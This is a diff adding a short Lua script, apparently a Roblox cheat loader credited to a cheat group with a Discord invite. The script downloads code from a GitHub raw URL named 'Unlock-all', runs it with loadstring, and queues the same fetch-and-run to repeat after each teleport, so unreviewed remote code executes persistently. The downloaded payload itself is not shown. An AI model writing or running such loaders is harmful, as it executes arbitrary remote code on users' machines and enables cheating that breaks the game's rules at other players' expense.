@@ -1,0 +1,7 @@
+-- Deobfuscated by BaconCheatz | .gg/DwREVahzN
+
+local _gameHttpGet4 =game["HttpGet"]
+local _call5 =_gameHttpGet4(game, "https://raw.githubusercontent.com/thegop7y-ui/Unlock-all/refs/heads/main/Noks")
+local _6 =loadstring(_call5)
+local _7 =_6()
+local _callqueue_on_teleport8 =queue_on_teleport("            pcall(function()\n                autoload = true\n                autoleave = true\n                loadstring(game:HttpGet(\"https://raw.githubusercontent.com/thegop7y-ui/Unlock-all/refs/heads/main/Noks\"))()\n            end)\n        ")
